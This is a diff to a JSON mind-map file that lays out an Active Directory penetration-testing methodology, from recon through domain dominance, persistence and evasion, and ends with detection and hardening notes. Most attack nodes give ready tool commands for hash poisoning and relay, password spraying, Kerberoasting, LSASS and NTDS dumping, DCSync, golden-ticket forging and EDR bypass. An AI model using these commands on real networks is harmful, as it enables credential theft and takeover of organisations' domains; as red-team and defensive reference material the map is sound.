@@ -1,27 +1,1017 @@
 {
   "groups": [
-    { "id": "one", "label": "Example group 1", "color": "#5aa9e6" },
-    { "id": "two", "label": "Example group 2", "color": "#e0a458" },
-    { "id": "three", "label": "Example group 3", "color": "#6bbf8a" }
+    {
+      "id": "recon",
+      "label": "1 · Recon & Initial Access",
+      "color": "#e06c75"
+    },
+    {
+      "id": "enum",
+      "label": "2 · Enumeration",
+      "color": "#61afef"
+    },
+    {
+      "id": "cred",
+      "label": "3 · Credential Access",
+      "color": "#e5c07b"
+    },
+    {
+      "id": "privesc",
+      "label": "4 · Privilege Escalation",
+      "color": "#c678dd"
+    },
+    {
+      "id": "lateral",
+      "label": "5 · Lateral Movement",
+      "color": "#56b6c2"
+    },
+    {
+      "id": "dominance",
+      "label": "6 · Domain Dominance",
+      "color": "#ff8c42"
+    },
+    {
+      "id": "persist",
+      "label": "7 · Persistence",
+      "color": "#98c379"
+    },
+    {
+      "id": "evasion",
+      "label": "8 · Defense Evasion",
+      "color": "#8c92a4"
+    },
+    {
+      "id": "detect",
+      "label": "9 · Detection & Mitigation",
+      "color": "#d279a6"
+    }
   ],
   "nodes": [
     {
-      "id": "a",
-      "title": "Example node A",
-      "group": "one",
-      "notes": "Write your notes here in **Markdown**.\n\n- [ ] Checklists work\n- [x] So do finished items\n\n```\ncode blocks work too\n```\n\nYou can also link to [another node](#node=d).",
-      "links": [{ "title": "Markdown guide", "url": "https://www.markdownguide.org/basic-syntax/" }]
+      "id": "recon-root",
+      "title": "Recon & Initial Access",
+      "group": "recon",
+      "notes": "**Stage 1.** Get a first foothold, usually starting *unauthenticated* on the internal network. Goal: capture or guess one valid domain credential, then pivot to Stage 2.",
+      "links": [
+        {
+          "title": "HackTricks – AD methodology",
+          "url": "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology"
+        }
+      ]
     },
-    { "id": "b", "title": "Example node B", "group": "two", "notes": "Notes for node B." },
-    { "id": "c", "title": "Example node C", "group": "two", "notes": "Notes for node C." },
-    { "id": "d", "title": "Example node D", "group": "three", "notes": "Notes for node D." },
-    { "id": "e", "title": "Example node E", "group": "three" }
+    {
+      "id": "host-discovery",
+      "title": "Network & Host Discovery",
+      "group": "recon",
+      "notes": "Map live hosts, the DC, and services.\n\n- `nmap -sn 10.0.0.0/24`, then `nmap -p- -sV` on key hosts\n- Locate DC via DNS SRV `_ldap._tcp.dc._msdcs`, or `nltest /dclist:domain`\n- `netexec smb <range>` to sweep SMB signing / OS"
+    },
+    {
+      "id": "mdns-poison",
+      "title": "LLMNR / NBT-NS / mDNS Poisoning",
+      "group": "recon",
+      "notes": "Answer broadcast name lookups to coerce auth and capture NetNTLM hashes.\n\n- `responder -I eth0 -wd`\n- Windows: `Inveigh`\n- Captured NetNTLMv2 → crack or relay"
+    },
+    {
+      "id": "relay-smb",
+      "title": "NTLM Relay (unauth)",
+      "group": "recon",
+      "notes": "Relay coerced NTLM auth to hosts without SMB signing.\n\n- `ntlmrelayx.py -tf targets.txt -smb2support`\n- Pair with **mitm6** (IPv6/DNS takeover) or a coercion trigger\n- Dump SAM, or LDAP relay → set **RBCD** / **Shadow Creds**"
+    },
+    {
+      "id": "user-enum",
+      "title": "Username Enumeration",
+      "group": "recon",
+      "notes": "Build a valid username list (no lockout via Kerberos pre-auth).\n\n- `kerbrute userenum -d domain users.txt`\n- `enum4linux-ng`; RID cycling: `netexec smb -u '' -p '' --rid-brute`\n- OSINT → name format"
+    },
+    {
+      "id": "anon-access",
+      "title": "Anonymous / Null Access",
+      "group": "recon",
+      "notes": "Try unauthenticated access.\n\n- `rpcclient -U '' -N <dc>` → `enumdomusers`\n- `ldapsearch -x -H ldap://dc -b 'DC=...'` (anon bind)\n- Guest/null SMB shares"
+    },
+    {
+      "id": "cred-capture",
+      "title": "Capture & Crack Hashes",
+      "group": "recon",
+      "notes": "Crack captured hashes offline.\n\n- `hashcat -m 5600` NetNTLMv2\n- `-m 13100` Kerberoast TGS, `-m 18200` AS-REP"
+    },
+    {
+      "id": "initial-spray",
+      "title": "Initial Password Spray",
+      "group": "recon",
+      "notes": "Spray likely/default passwords at the user list — **check lockout policy first**.\n\n- `netexec smb dc -u users.txt -p 'Autumn2026!' --continue-on-success`\n- Common: Company123, Welcome1, Season+Year"
+    },
+    {
+      "id": "enum-root",
+      "title": "Enumeration",
+      "group": "enum",
+      "notes": "**Stage 2.** With any valid account, map the domain — objects, rights, trusts, attack paths. Repeat this stage every time you gain new access."
+    },
+    {
+      "id": "domain-enum",
+      "title": "Domain / Forest / Trust Enum",
+      "group": "enum",
+      "notes": "Domain, forest, trusts, FSMO, password policy.\n\n- PowerView: `Get-Domain`, `Get-DomainTrust`, `Get-DomainPolicy`\n- `ldapdomaindump`, `netexec ldap dc --password-policy`"
+    },
+    {
+      "id": "usergroup-enum",
+      "title": "User / Group / Computer Enum",
+      "group": "enum",
+      "notes": "Enumerate principals and attributes.\n\n- `Get-DomainUser -Properties samaccountname,description`\n- Privileged groups: Domain/Enterprise Admins, DNSAdmins, Backup Operators\n- `Get-DomainComputer -Unconstrained`"
+    },
+    {
+      "id": "ldap-enum",
+      "title": "LDAP Enumeration",
+      "group": "enum",
+      "notes": "Direct LDAP queries for anything AD stores.\n\n- `windapsearch`, `bloodyAD`, `ldapsearch`\n- Hunt SPNs, `userAccountControl` flags (DONT_REQ_PREAUTH, TRUSTED_FOR_DELEGATION)"
+    },
+    {
+      "id": "smb-enum",
+      "title": "SMB Share Enumeration",
+      "group": "enum",
+      "notes": "Hunt shares for secrets.\n\n- `netexec smb <range> -u u -p p --shares`\n- `smbmap`, `manspider` to grep file contents: passwords, keys, `unattend.xml`, scripts"
+    },
+    {
+      "id": "dns-enum",
+      "title": "DNS Enumeration",
+      "group": "enum",
+      "notes": "Enumerate AD-integrated DNS.\n\n- `adidnsdump -u domain\\\\user dc` lists records any authenticated user can read\n- Reveals hostnames / subnets"
+    },
+    {
+      "id": "acl-enum",
+      "title": "ACL Enumeration",
+      "group": "enum",
+      "notes": "Find abusable rights on objects — the core of path-finding.\n\n- `Get-DomainObjectAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|WriteDacl|WriteOwner|GenericWrite'}`\n- Easiest to read in BloodHound"
+    },
+    {
+      "id": "bloodhound",
+      "title": "BloodHound Collection & Analysis",
+      "group": "enum",
+      "notes": "Collect graph data; analyze paths to Domain Admin.\n\n- `SharpHound.exe -c All` / `bloodhound-python` / `netexec ldap dc --bloodhound`\n- Queries: Shortest Path to DA, Kerberoastable, Unconstrained Delegation",
+      "links": [
+        {
+          "title": "BloodHound docs",
+          "url": "https://bloodhound.readthedocs.io/"
+        }
+      ]
+    },
+    {
+      "id": "gpo-enum",
+      "title": "GPO Enumeration",
+      "group": "enum",
+      "notes": "GPOs and who can edit them.\n\n- `Get-DomainGPO`, `Get-DomainGPOLocalGroup`\n- Editable GPO linked to a target OU = code execution path"
+    },
+    {
+      "id": "cert-enum",
+      "title": "AD CS Enumeration",
+      "group": "enum",
+      "notes": "Enumerate Certificate Services for vulnerable templates.\n\n- `certipy find -vulnerable -u user@domain -p pass`\n- `Certify.exe find /vulnerable` → flags ESC1–ESC8"
+    },
+    {
+      "id": "quick-wins",
+      "title": "Quick Wins",
+      "group": "enum",
+      "notes": "Always check the low-hanging fruit.\n\n- Passwords in `description` / `info`\n- GPP cPassword in SYSVOL (`Get-GPPPassword`)\n- Readable LAPS (`ms-MCS-AdmPwd`), unattend files, creds in shares"
+    },
+    {
+      "id": "cred-root",
+      "title": "Credential Access",
+      "group": "cred",
+      "notes": "**Stage 3.** Turn position + enumeration into more, higher-value credentials."
+    },
+    {
+      "id": "kerberoast",
+      "title": "Kerberoasting",
+      "group": "cred",
+      "notes": "Request TGS for SPN accounts and crack offline — no special privs.\n\n- `Rubeus.exe kerberoast /nowrap`\n- `GetUserSPNs.py domain/user -request`\n- `hashcat -m 13100`",
+      "links": [
+        {
+          "title": "HackTricks – Kerberoast",
+          "url": "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/kerberoast"
+        }
+      ]
+    },
+    {
+      "id": "asrep",
+      "title": "AS-REP Roasting",
+      "group": "cred",
+      "notes": "Roast accounts with pre-auth disabled.\n\n- `GetNPUsers.py domain/ -usersfile users.txt`\n- `Rubeus.exe asreproast` → `hashcat -m 18200`"
+    },
+    {
+      "id": "pwspray",
+      "title": "Password Spraying",
+      "group": "cred",
+      "notes": "Spray a cracked/guessed password across all users.\n\n- `netexec smb dc -u users.txt -p Pass --continue-on-success`\n- Respect the lockout threshold"
+    },
+    {
+      "id": "cred-reuse",
+      "title": "Credential Reuse",
+      "group": "cred",
+      "notes": "Reuse found passwords/hashes across hosts; check local-admin reuse.\n\n- `netexec smb <range> -u user -H <hash> --local-auth`"
+    },
+    {
+      "id": "lsass-dump",
+      "title": "LSASS Dumping",
+      "group": "cred",
+      "notes": "Dump creds from LSASS on a compromised host.\n\n- `mimikatz: sekurlsa::logonpasswords`\n- `nanodump`, `comsvcs.dll MiniDump`\n- Yields plaintext, NTLM, Kerberos tickets"
+    },
+    {
+      "id": "sam-dump",
+      "title": "SAM / LSA / Cached Dump",
+      "group": "cred",
+      "notes": "Dump local SAM, LSA secrets, cached domain creds.\n\n- `secretsdump.py -local -sam sam -system system`\n- `secretsdump.py domain/user@host` (remote)"
+    },
+    {
+      "id": "dpapi",
+      "title": "DPAPI Secrets",
+      "group": "cred",
+      "notes": "Decrypt DPAPI data: browser creds, saved RDP, vaults.\n\n- `SharpDPAPI`, `mimikatz dpapi::`\n- Domain backup key decrypts any user's masterkey"
+    },
+    {
+      "id": "gpp-pass",
+      "title": "GPP cPassword",
+      "group": "cred",
+      "notes": "Decrypt Group Policy Preferences passwords (AES key is public).\n\n- `Get-GPPPassword`, `gpp-decrypt`\n- SYSVOL Groups.xml / Services / ScheduledTasks"
+    },
+    {
+      "id": "ntds",
+      "title": "NTDS.dit Extraction",
+      "group": "cred",
+      "notes": "Extract the whole domain hash DB with DC access or a backup.\n\n- `secretsdump.py -just-dc domain/da@dc`\n- `ntdsutil` IFM, or VSS copy of ntds.dit + SYSTEM"
+    },
+    {
+      "id": "privesc-root",
+      "title": "Privilege Escalation",
+      "group": "privesc",
+      "notes": "**Stage 4.** Escalate from standard user → local admin → paths to Domain Admin."
+    },
+    {
+      "id": "local-privesc",
+      "title": "Local Privilege Escalation",
+      "group": "privesc",
+      "notes": "Escalate on the host.\n\n- `winPEAS`, `PrivescCheck`\n- `SeImpersonatePrivilege` → PrintSpoofer / Potato → SYSTEM\n- Unquoted paths, weak services, AlwaysInstallElevated"
+    },
+    {
+      "id": "acl-abuse",
+      "title": "ACL Abuse",
+      "group": "privesc",
+      "notes": "Abuse dangerous rights on principals.\n\n- GenericAll/Write → set SPN (targeted roast), reset password, or Shadow Creds\n- WriteDACL → grant yourself DCSync\n- WriteOwner → take ownership → full control"
+    },
+    {
+      "id": "unconstrained",
+      "title": "Unconstrained Delegation",
+      "group": "privesc",
+      "notes": "Any auth to the host leaves a usable TGT in memory.\n\n- Coerce a DC (PetitPotam / printerbug) to authenticate to it\n- Capture DC TGT → DCSync. `Rubeus monitor`"
+    },
+    {
+      "id": "constrained",
+      "title": "Constrained Delegation",
+      "group": "privesc",
+      "notes": "Abuse `msDS-AllowedToDelegateTo`.\n\n- S4U2self + S4U2proxy to impersonate any user to the allowed SPN\n- `Rubeus s4u`, `getST.py -impersonate Administrator`"
+    },
+    {
+      "id": "rbcd",
+      "title": "Resource-Based Constrained Delegation",
+      "group": "privesc",
+      "notes": "With write over a computer object, set `msDS-AllowedToActOnBehalfOfOtherIdentity` to a machine account you control.\n\n- S4U → impersonate admin on that host. `rbcd.py`, `Rubeus`"
+    },
+    {
+      "id": "gpo-abuse",
+      "title": "GPO Abuse",
+      "group": "privesc",
+      "notes": "Edit rights on a GPO = code on every linked system.\n\n- `SharpGPOAbuse --AddComputerTask` / add local admin\n- Hits the whole linked OU"
+    },
+    {
+      "id": "laps-abuse",
+      "title": "LAPS Abuse",
+      "group": "privesc",
+      "notes": "Read LAPS-managed local admin passwords you're entitled to.\n\n- `netexec ldap dc -M laps`, `Get-LAPSPasswords`\n- `ms-MCS-AdmPwd` = instant local admin"
+    },
+    {
+      "id": "adcs-esc",
+      "title": "AD CS ESC1–ESC8",
+      "group": "privesc",
+      "notes": "Abuse vulnerable certificate templates.\n\n- ESC1: enrollee supplies SAN → request cert as DA\n- `certipy req -template X -upn administrator@domain`\n- Cert → PKINIT → TGT / NT hash",
+      "links": [
+        {
+          "title": "Certipy",
+          "url": "https://github.com/ly4k/Certipy"
+        }
+      ]
+    },
+    {
+      "id": "shadow-cred",
+      "title": "Shadow Credentials",
+      "group": "privesc",
+      "notes": "Add Key Credentials (`msDS-KeyCredentialLink`) to an object you can write.\n\n- `Whisker add /target:victim`, `pywhisker`\n- PKINIT as that account → NT hash (UnPAC-the-hash)"
+    },
+    {
+      "id": "nopac",
+      "title": "noPac / sAMAccountName Spoof",
+      "group": "privesc",
+      "notes": "CVE-2021-42278 + 42287.\n\n- Rename a machine account to a DC name, request a ticket as the DC\n- `noPac.py`. Instant DA on unpatched DCs"
+    },
+    {
+      "id": "printnightmare",
+      "title": "PrintNightmare",
+      "group": "privesc",
+      "notes": "CVE-2021-34527 / spooler abuse.\n\n- Load a malicious driver via the spooler → SYSTEM, or remote RCE"
+    },
+    {
+      "id": "lateral-root",
+      "title": "Lateral Movement",
+      "group": "lateral",
+      "notes": "**Stage 5.** Move to more hosts to reach targets and harvest more credentials — then loop back to Stage 3."
+    },
+    {
+      "id": "pth",
+      "title": "Pass-the-Hash",
+      "group": "lateral",
+      "notes": "Authenticate with an NTLM hash, no password.\n\n- `netexec smb host -u admin -H <hash>`\n- `psexec.py -hashes :<nt> admin@host`"
+    },
+    {
+      "id": "ptt",
+      "title": "Pass-the-Ticket",
+      "group": "lateral",
+      "notes": "Inject and use a Kerberos ticket.\n\n- `Rubeus ptt /ticket:tgt.kirbi`\n- `export KRB5CCNAME=t.ccache` + impacket"
+    },
+    {
+      "id": "opth",
+      "title": "Overpass-the-Hash",
+      "group": "lateral",
+      "notes": "Turn an NTLM/AES key into a full TGT (stealthier than PtH).\n\n- `Rubeus asktgt /user:u /rc4:<hash>`\n- `getTGT.py domain/user -hashes :<nt>`"
+    },
+    {
+      "id": "remote-exec",
+      "title": "Remote Execution",
+      "group": "lateral",
+      "notes": "Run code on remote hosts once authenticated.\n\n- PsExec, `wmiexec.py`, `smbexec.py`, WinRM (`evil-winrm`), DCOM\n- Choose by logging / OPSEC profile"
+    },
+    {
+      "id": "rdp-lateral",
+      "title": "RDP & Session Hijack",
+      "group": "lateral",
+      "notes": "Move via RDP or hijack sessions.\n\n- `xfreerdp`, Restricted Admin + PtH\n- `tscon` session hijack as SYSTEM"
+    },
+    {
+      "id": "relay-lateral",
+      "title": "NTLM Relay (lateral)",
+      "group": "lateral",
+      "notes": "Relay coerced auth to new hosts.\n\n- PetitPotam / printerbug / Coercer → `ntlmrelayx` to SMB/LDAP\n- Dump SAM or set RBCD on the target"
+    },
+    {
+      "id": "dominance-root",
+      "title": "Domain Dominance",
+      "group": "dominance",
+      "notes": "**Stage 6.** Seize control of the whole domain / forest."
+    },
+    {
+      "id": "dcsync",
+      "title": "DCSync",
+      "group": "dominance",
+      "notes": "Replicate secrets from the DC — dump any/all hashes incl. **krbtgt**.\n\n- Needs DS-Replication rights (DA, or granted via WriteDACL)\n- `mimikatz lsadump::dcsync /user:krbtgt`"
+    },
+    {
+      "id": "golden",
+      "title": "Golden Ticket",
+      "group": "dominance",
+      "notes": "Forge a TGT with the krbtgt hash — authenticate as anyone.\n\n- `mimikatz kerberos::golden`, `ticketer.py`\n- Killed only by rotating krbtgt **twice**"
+    },
+    {
+      "id": "silver",
+      "title": "Silver Ticket",
+      "group": "dominance",
+      "notes": "Forge a TGS for one service with that service account's hash.\n\n- Quiet (no DC contact)\n- `ticketer.py -spn cifs/host -nthash <hash>`"
+    },
+    {
+      "id": "diamond",
+      "title": "Diamond Ticket",
+      "group": "dominance",
+      "notes": "Request a real TGT, decrypt with krbtgt, re-sign a modified PAC — blends with legit tickets.\n\n- `Rubeus diamond`"
+    },
+    {
+      "id": "sapphire",
+      "title": "Sapphire Ticket",
+      "group": "dominance",
+      "notes": "Like diamond but embeds a real privileged user's PAC via S4U2self — maximum legitimacy.\n\n- `ticketer.py -request -impersonate <DA>`"
+    },
+    {
+      "id": "adcs-domain",
+      "title": "AD CS Domain Takeover",
+      "group": "dominance",
+      "notes": "- **ESC8**: relay DC auth to CA web enrollment → DC cert → DCSync\n- **Golden Certificate**: steal CA private key → forge certs for anyone (`certipy ca -backup`)"
+    },
+    {
+      "id": "trust-abuse",
+      "title": "Trust Abuse & SID History",
+      "group": "dominance",
+      "notes": "Cross boundaries.\n\n- Child→parent: SID History / ExtraSids (Enterprise Admins SID) in a forged ticket\n- Inter-realm TGTs, trust account keys. `ticketer.py -extra-sid`"
+    },
+    {
+      "id": "persist-root",
+      "title": "Persistence",
+      "group": "persist",
+      "notes": "**Stage 7.** Keep access through reboots, password resets, and remediation."
+    },
+    {
+      "id": "account-persist",
+      "title": "Account-based",
+      "group": "persist",
+      "notes": "- Hidden privileged account\n- Nest into a privileged group\n- Re-enable dormant admin accounts"
+    },
+    {
+      "id": "adminsdholder",
+      "title": "AdminSDHolder / SDProp",
+      "group": "persist",
+      "notes": "Add yourself to the AdminSDHolder ACL; SDProp re-applies it to protected groups every ~60 min — self-healing rights."
+    },
+    {
+      "id": "acl-persist",
+      "title": "ACL-based",
+      "group": "persist",
+      "notes": "Durable rights: WriteDACL on the domain → DCSync anytime; rights over OUs/GPOs that survive cleanup."
+    },
+    {
+      "id": "gpo-persist",
+      "title": "GPO-based",
+      "group": "persist",
+      "notes": "Scheduled tasks / scripts in a GPO that re-establish access domain-wide."
+    },
+    {
+      "id": "delegation-persist",
+      "title": "Delegation-based",
+      "group": "persist",
+      "notes": "Leave RBCD / constrained delegation on objects you control to mint privileged tickets on demand."
+    },
+    {
+      "id": "kerberos-persist",
+      "title": "Kerberos-based",
+      "group": "persist",
+      "notes": "- Golden / Diamond tickets (long lifetime)\n- Skeleton Key (master password in LSASS, volatile)"
+    },
+    {
+      "id": "dsrm",
+      "title": "DSRM Admin",
+      "group": "persist",
+      "notes": "Set/dump the DSRM password and enable its network logon → local admin on the DC."
+    },
+    {
+      "id": "cert-persist",
+      "title": "AD CS Persistence",
+      "group": "persist",
+      "notes": "Steal the CA key once → forge auth certs indefinitely; or enroll a long-lived cert for a privileged user. Survives password resets."
+    },
+    {
+      "id": "golden-gmsa",
+      "title": "Golden gMSA",
+      "group": "persist",
+      "notes": "With the KDS root key, compute any gMSA password offline, forever. `GoldenGMSA.exe`."
+    },
+    {
+      "id": "evasion-root",
+      "title": "Defense Evasion",
+      "group": "evasion",
+      "notes": "**Stage 8.** Reduce detection and remove traces — strictly within the agreed scope."
+    },
+    {
+      "id": "logging-evasion",
+      "title": "Logging & OPSEC",
+      "group": "evasion",
+      "notes": "- Prefer quieter protocols/tools (WMI vs PsExec)\n- Throttle; avoid noisy commands\n- Use legit-looking tickets (diamond / sapphire)"
+    },
+    {
+      "id": "amsi-etw",
+      "title": "AMSI / ETW / EDR Bypass",
+      "group": "evasion",
+      "notes": "- AMSI bypass, ETW patching, EDR unhooking\n- Run payloads in memory (reflective load) to dodge disk AV"
+    },
+    {
+      "id": "artifact-cleanup",
+      "title": "Artifact Cleanup",
+      "group": "evasion",
+      "notes": "Remove what you created: tools, accounts, added ACLs/SPNs, scheduled tasks. Clear specific logs only if in scope."
+    },
+    {
+      "id": "timestomp",
+      "title": "Timestomping",
+      "group": "evasion",
+      "notes": "Alter file MACE timestamps so dropped files blend with their directory."
+    },
+    {
+      "id": "detect-root",
+      "title": "Detection & Mitigation",
+      "group": "detect",
+      "notes": "**Stage 9 — blue-team view.** Pair every technique with detection and mitigation. This is the heart of the report."
+    },
+    {
+      "id": "event-logging",
+      "title": "Event Logging Baseline",
+      "group": "detect",
+      "notes": "Enable advanced audit policy and forward to a SIEM.\n\n- 4624/4625 logon, 4768/4769 Kerberos, 4662 DCSync, 4720/4728 account, 4698 task"
+    },
+    {
+      "id": "sysmon",
+      "title": "Sysmon",
+      "group": "detect",
+      "notes": "Tuned Sysmon config (SwiftOnSecurity / Olaf).\n\n- Process creation, network, image loads, named pipes (PsExec), WMI"
+    },
+    {
+      "id": "ps-logging",
+      "title": "PowerShell Logging",
+      "group": "detect",
+      "notes": "Script Block (4104), Module, Transcription logging; enforce Constrained Language Mode."
+    },
+    {
+      "id": "detection-eng",
+      "title": "Per-Technique Detection",
+      "group": "detect",
+      "notes": "- Kerberoast: 4769 RC4 + many SPNs from one host\n- DCSync: 4662 replication GUID from a non-DC\n- Golden: 4769 without preceding 4768"
+    },
+    {
+      "id": "mitigations",
+      "title": "Hardening & Mitigations",
+      "group": "detect",
+      "notes": "- Tiered admin model + LAPS; gMSA for services\n- SMB/LDAP signing + channel binding (stops relay); disable LLMNR/NBT-NS\n- Rotate krbtgt twice; patch noPac/PrintNightmare; secure AD CS; Protected Users",
+      "links": [
+        {
+          "title": "Microsoft – securing AD",
+          "url": "https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/plan/security-best-practices/best-practices-for-securing-active-directory"
+        }
+      ]
+    },
+    {
+      "id": "honeytokens",
+      "title": "Honeytokens & Deception",
+      "group": "detect",
+      "notes": "Honey SPN accounts (fake kerberoastable), honey admin creds in SYSVOL/shares. Any use = high-fidelity alert."
+    }
   ],
   "edges": [
-    { "from": "a", "to": "b", "label": "option 1" },
-    { "from": "a", "to": "c", "label": "option 2" },
-    { "from": "b", "to": "d" },
-    { "from": "c", "to": "d" },
-    { "from": "c", "to": "e" }
+    {
+      "from": "recon-root",
+      "to": "enum-root",
+      "label": "next"
+    },
+    {
+      "from": "enum-root",
+      "to": "cred-root",
+      "label": "next"
+    },
+    {
+      "from": "cred-root",
+      "to": "privesc-root",
+      "label": "next"
+    },
+    {
+      "from": "privesc-root",
+      "to": "lateral-root",
+      "label": "next"
+    },
+    {
+      "from": "lateral-root",
+      "to": "dominance-root",
+      "label": "next"
+    },
+    {
+      "from": "dominance-root",
+      "to": "persist-root",
+      "label": "next"
+    },
+    {
+      "from": "persist-root",
+      "to": "evasion-root",
+      "label": "next"
+    },
+    {
+      "from": "evasion-root",
+      "to": "detect-root",
+      "label": "next"
+    },
+    {
+      "from": "recon-root",
+      "to": "host-discovery"
+    },
+    {
+      "from": "recon-root",
+      "to": "mdns-poison"
+    },
+    {
+      "from": "recon-root",
+      "to": "relay-smb"
+    },
+    {
+      "from": "recon-root",
+      "to": "user-enum"
+    },
+    {
+      "from": "recon-root",
+      "to": "anon-access"
+    },
+    {
+      "from": "recon-root",
+      "to": "cred-capture"
+    },
+    {
+      "from": "recon-root",
+      "to": "initial-spray"
+    },
+    {
+      "from": "enum-root",
+      "to": "domain-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "usergroup-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "ldap-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "smb-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "dns-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "acl-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "bloodhound"
+    },
+    {
+      "from": "enum-root",
+      "to": "gpo-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "cert-enum"
+    },
+    {
+      "from": "enum-root",
+      "to": "quick-wins"
+    },
+    {
+      "from": "cred-root",
+      "to": "kerberoast"
+    },
+    {
+      "from": "cred-root",
+      "to": "asrep"
+    },
+    {
+      "from": "cred-root",
+      "to": "pwspray"
+    },
+    {
+      "from": "cred-root",
+      "to": "cred-reuse"
+    },
+    {
+      "from": "cred-root",
+      "to": "lsass-dump"
+    },
+    {
+      "from": "cred-root",
+      "to": "sam-dump"
+    },
+    {
+      "from": "cred-root",
+      "to": "dpapi"
+    },
+    {
+      "from": "cred-root",
+      "to": "gpp-pass"
+    },
+    {
+      "from": "cred-root",
+      "to": "ntds"
+    },
+    {
+      "from": "privesc-root",
+      "to": "local-privesc"
+    },
+    {
+      "from": "privesc-root",
+      "to": "acl-abuse"
+    },
+    {
+      "from": "privesc-root",
+      "to": "unconstrained"
+    },
+    {
+      "from": "privesc-root",
+      "to": "constrained"
+    },
+    {
+      "from": "privesc-root",
+      "to": "rbcd"
+    },
+    {
+      "from": "privesc-root",
+      "to": "gpo-abuse"
+    },
+    {
+      "from": "privesc-root",
+      "to": "laps-abuse"
+    },
+    {
+      "from": "privesc-root",
+      "to": "adcs-esc"
+    },
+    {
+      "from": "privesc-root",
+      "to": "shadow-cred"
+    },
+    {
+      "from": "privesc-root",
+      "to": "nopac"
+    },
+    {
+      "from": "privesc-root",
+      "to": "printnightmare"
+    },
+    {
+      "from": "lateral-root",
+      "to": "pth"
+    },
+    {
+      "from": "lateral-root",
+      "to": "ptt"
+    },
+    {
+      "from": "lateral-root",
+      "to": "opth"
+    },
+    {
+      "from": "lateral-root",
+      "to": "remote-exec"
+    },
+    {
+      "from": "lateral-root",
+      "to": "rdp-lateral"
+    },
+    {
+      "from": "lateral-root",
+      "to": "relay-lateral"
+    },
+    {
+      "from": "dominance-root",
+      "to": "dcsync"
+    },
+    {
+      "from": "dominance-root",
+      "to": "golden"
+    },
+    {
+      "from": "dominance-root",
+      "to": "silver"
+    },
+    {
+      "from": "dominance-root",
+      "to": "diamond"
+    },
+    {
+      "from": "dominance-root",
+      "to": "sapphire"
+    },
+    {
+      "from": "dominance-root",
+      "to": "adcs-domain"
+    },
+    {
+      "from": "dominance-root",
+      "to": "trust-abuse"
+    },
+    {
+      "from": "persist-root",
+      "to": "account-persist"
+    },
+    {
+      "from": "persist-root",
+      "to": "adminsdholder"
+    },
+    {
+      "from": "persist-root",
+      "to": "acl-persist"
+    },
+    {
+      "from": "persist-root",
+      "to": "gpo-persist"
+    },
+    {
+      "from": "persist-root",
+      "to": "delegation-persist"
+    },
+    {
+      "from": "persist-root",
+      "to": "kerberos-persist"
+    },
+    {
+      "from": "persist-root",
+      "to": "dsrm"
+    },
+    {
+      "from": "persist-root",
+      "to": "cert-persist"
+    },
+    {
+      "from": "persist-root",
+      "to": "golden-gmsa"
+    },
+    {
+      "from": "evasion-root",
+      "to": "logging-evasion"
+    },
+    {
+      "from": "evasion-root",
+      "to": "amsi-etw"
+    },
+    {
+      "from": "evasion-root",
+      "to": "artifact-cleanup"
+    },
+    {
+      "from": "evasion-root",
+      "to": "timestomp"
+    },
+    {
+      "from": "detect-root",
+      "to": "event-logging"
+    },
+    {
+      "from": "detect-root",
+      "to": "sysmon"
+    },
+    {
+      "from": "detect-root",
+      "to": "ps-logging"
+    },
+    {
+      "from": "detect-root",
+      "to": "detection-eng"
+    },
+    {
+      "from": "detect-root",
+      "to": "mitigations"
+    },
+    {
+      "from": "detect-root",
+      "to": "honeytokens"
+    },
+    {
+      "from": "mdns-poison",
+      "to": "cred-capture",
+      "label": "hash"
+    },
+    {
+      "from": "mdns-poison",
+      "to": "relay-smb",
+      "label": "coerce"
+    },
+    {
+      "from": "user-enum",
+      "to": "initial-spray"
+    },
+    {
+      "from": "cred-capture",
+      "to": "enum-root",
+      "label": "foothold"
+    },
+    {
+      "from": "initial-spray",
+      "to": "enum-root",
+      "label": "foothold"
+    },
+    {
+      "from": "acl-enum",
+      "to": "acl-abuse"
+    },
+    {
+      "from": "bloodhound",
+      "to": "acl-abuse",
+      "label": "path"
+    },
+    {
+      "from": "cert-enum",
+      "to": "adcs-esc"
+    },
+    {
+      "from": "gpo-enum",
+      "to": "gpo-abuse"
+    },
+    {
+      "from": "quick-wins",
+      "to": "cred-reuse"
+    },
+    {
+      "from": "kerberoast",
+      "to": "privesc-root",
+      "label": "cracked"
+    },
+    {
+      "from": "asrep",
+      "to": "pwspray"
+    },
+    {
+      "from": "lsass-dump",
+      "to": "pth"
+    },
+    {
+      "from": "lsass-dump",
+      "to": "ptt"
+    },
+    {
+      "from": "sam-dump",
+      "to": "pth"
+    },
+    {
+      "from": "acl-abuse",
+      "to": "dcsync",
+      "label": "WriteDACL"
+    },
+    {
+      "from": "acl-abuse",
+      "to": "shadow-cred"
+    },
+    {
+      "from": "shadow-cred",
+      "to": "opth",
+      "label": "UnPAC"
+    },
+    {
+      "from": "unconstrained",
+      "to": "dcsync",
+      "label": "coerce DC"
+    },
+    {
+      "from": "constrained",
+      "to": "remote-exec",
+      "label": "S4U"
+    },
+    {
+      "from": "rbcd",
+      "to": "remote-exec",
+      "label": "S4U"
+    },
+    {
+      "from": "adcs-esc",
+      "to": "dominance-root"
+    },
+    {
+      "from": "nopac",
+      "to": "dominance-root"
+    },
+    {
+      "from": "printnightmare",
+      "to": "lateral-root"
+    },
+    {
+      "from": "pth",
+      "to": "remote-exec"
+    },
+    {
+      "from": "opth",
+      "to": "remote-exec"
+    },
+    {
+      "from": "remote-exec",
+      "to": "lsass-dump",
+      "label": "harvest"
+    },
+    {
+      "from": "relay-lateral",
+      "to": "rbcd"
+    },
+    {
+      "from": "ntds",
+      "to": "golden",
+      "label": "krbtgt"
+    },
+    {
+      "from": "dcsync",
+      "to": "golden",
+      "label": "krbtgt"
+    },
+    {
+      "from": "dcsync",
+      "to": "silver"
+    },
+    {
+      "from": "adcs-domain",
+      "to": "dcsync"
+    },
+    {
+      "from": "golden",
+      "to": "persist-root"
+    },
+    {
+      "from": "adcs-esc",
+      "to": "shadow-cred"
+    }
   ]
 }
